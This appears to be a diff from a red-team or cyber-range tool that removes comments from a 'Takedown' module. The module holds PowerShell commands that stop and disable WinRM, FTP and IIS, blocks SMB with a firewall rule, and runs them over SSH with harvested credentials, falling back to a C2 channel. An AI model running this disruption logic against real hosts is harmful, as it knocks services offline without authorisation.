@@ -14,8 +14,6 @@ TAKEDOWN_MODES = ("stop", "stop_mask") + HARD_MODES
 BIN_SUFFIX = ".tlaloc-off"
 CONF_SUFFIX = ".tlaloc-bak"
 
-# Config paths cannot be derived the way ExecStart is, so scored services are
-# listed; unknown services degrade to rename-only.
 SERVICE_CONFS = {
     "nginx": ("/etc/nginx/nginx.conf",),
     "apache2": ("/etc/apache2/apache2.conf",),
@@ -35,8 +33,6 @@ SERVICE_CONFS = {
     "splunk": ("/opt/splunk/etc/splunk-launch.conf",),
 }
 
-# Intel carries package slugs, not installed unit names (apache -> apache2):
-# first active alias wins, else first with a unit file.
 UNIT_ALIASES = {
     "apache": ("apache2", "httpd"),
     "httpd": ("httpd", "apache2"),
@@ -44,8 +40,6 @@ UNIT_ALIASES = {
     "mysql": ("mariadb",),
     "mariadb": ("mysql",),
     "exim": ("exim4",),
-    # roundcube is an apache vhost, splunk's scored :8000 is lighttpd on this
-    # range, and telnet is inetd-based (no telnet.service): they die with the daemon.
     "roundcube": ("apache2", "httpd"),
     "splunk": ("lighttpd", "splunk"),
     "telnet": ("openbsd-inetd", "inetutils-inetd", "xinetd", "telnetd"),
@@ -57,13 +51,10 @@ _SSH_UNITS = ("ssh", "sshd", "ssh.service", "sshd.service")
 _PORT_LISTEN_CHECK = ("if (Get-NetTCPConnection -LocalPort %d -State Listen "
                       "-ErrorAction SilentlyContinue) {'LISTENING'} else {'CLOSED'}")
 
-# Slugs come from nakon, matched as substrings; first match wins, so entry
-# order is load-bearing.
 WINDOWS_EFFECTS = [
     ("winrm", ("Stop-Service WinRM -Force -ErrorAction SilentlyContinue; "
                "Set-Service WinRM -StartupType Disabled",
                _PORT_LISTEN_CHECK % 5985, "winrm", "CLOSED")),
-    # :445 is held by the kernel srv2 driver and survives a LanmanServer stop — block instead.
     ("smb", ("Remove-NetFirewallRule -Name tlaloc-impact -ErrorAction SilentlyContinue; "
              "New-NetFirewallRule -Name tlaloc-impact -DisplayName 'blk smb' "
              "-Direction Inbound -LocalPort 445 -Protocol TCP -Action Block "
@@ -81,7 +72,6 @@ WINDOWS_EFFECTS = [
     ("ftp", ("Stop-Service ftpsvc -Force -ErrorAction SilentlyContinue; "
              "Set-Service ftpsvc -StartupType Disabled",
              "(Get-Service ftpsvc).Status", "ftp(ftpsvc)", "Stopped")),
-    # http.sys keeps :80 bound (503) after W3SVC stops, so the postcheck is service status.
     ("iis", ("Stop-Service W3SVC -Force -ErrorAction SilentlyContinue; "
              "Stop-Service WAS -Force -ErrorAction SilentlyContinue",
              "(Get-Service W3SVC).Status", "iis(w3svc)", "Stopped")),
@@ -103,7 +93,6 @@ WINDOWS_EFFECTS = [
 
 
 def windows_admin(fh):
-    """Windows Administrator is admin-equivalent: no privesc exists for the impact paths."""
     return bool(can_root(fh) or str((fh or {}).get("user", "")).lower()
                 in ("administrator", "admin"))
 
@@ -361,7 +350,6 @@ class Takedown(Effect):
             rc, out, err = ctx.ssh.ssh(ip, fh["user"], fh.get("password") or "", stop,
                                        timeout=60, windows=True, key_path=fh.get("key_path"))
         except Exception:
-            # Fall back to C2 if SSH login is closed (e.g. DC built-in Administrator disabled).
             via = self._windows_via_channel(ctx, ip, stop, check, label, expect)
             if via is not None:
                 return via
